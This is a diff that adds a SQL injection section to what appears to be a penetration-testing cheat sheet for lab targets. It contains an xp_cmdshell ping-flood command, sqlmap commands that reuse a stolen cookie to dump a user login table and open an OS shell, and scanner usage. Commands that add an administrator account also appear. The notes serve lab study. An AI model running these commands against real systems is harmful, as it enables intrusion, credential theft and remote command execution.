@@ -617,6 +617,41 @@ python3 poc.py --userip 10.10.1.13 --webport 8000 --lport 9001
 | `net user <account name> /Add` | Add a user account remotely. |
 | `net localgroup Administrators <account> /Add` | Granted admin privileges to the account. You can login by RDP without password. |
 
+# SQL Injection
+
+## Windows
+
+Useful MSSQL scripts:
+
+| SQL | Description |
+|--|--|
+| `exec master..xp_cmdshell 'ping www.certifiedhacker.com -l 65000 -t'` | Run command shell by SQL. |
+
+## Linux
+
+### sqlmap
+
+- Visit `http://www.moviescope.com/viewprofile.aspx?id=1`
+- Copy cookie value by running `document.cookie` in Firefox dev toolbar.
+
+| SQL | Description |
+|--|--|
+| `sqlmap -u "http://www.moviescope.com/viewprofile.aspx?id=1" --cookie="[cookie value]" --dbs` | Enumerates databases. |
+| `sqlmap -u "http://www.moviescope.com/viewprofile.aspx?id=1" --cookie="[cookie value]" -D moviescope --tables` | Enumerates tables in `moviescope` database. |
+| `sqlmap -u "http://www.moviescope.com/viewprofile.aspx?id=1" --cookie="[cookie value]" -D moviescope -T User_Login --dump` | Dump all the `User_Login` table content. |
+| `sqlmap -u "http://www.moviescope.com/viewprofile.aspx?id=1" --cookie="[cookie value]" --os-shell` | The prompt for an interactive OS shell. |
+
+### Detect SQL Injection Vulnerabilities using Damn Small SQLi Scanner (DSSS)
+
+- Visit `http://www.moviescope.com/viewprofile.aspx?id=1`
+- Copy cookie value by running `document.cookie` in browser dev toolbar.
+
+```bash
+cd /home/attacker/DSSS
+python3 dsss.py
+python3 dsss.py -u "http://www.moviescope.com/viewprofile.aspx?id=1" --cookie="[cookie value]"
+```
+
 # Tools with a lot of features and deserved a standalone page
 
 | Name | Child Page |
